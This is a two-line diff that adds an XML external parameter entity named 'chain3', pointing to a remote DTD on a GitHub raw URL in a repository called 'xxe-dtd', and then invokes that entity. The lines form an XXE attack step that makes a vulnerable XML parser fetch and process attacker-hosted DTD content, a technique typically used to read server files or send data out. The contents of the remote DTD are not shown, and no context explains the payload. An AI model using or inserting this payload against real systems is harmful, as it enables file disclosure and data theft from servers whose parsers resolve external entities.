@@ -1,0 +1,2 @@
+<!ENTITY % chain3 SYSTEM "https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/chain3.dtd">
+%chain3;
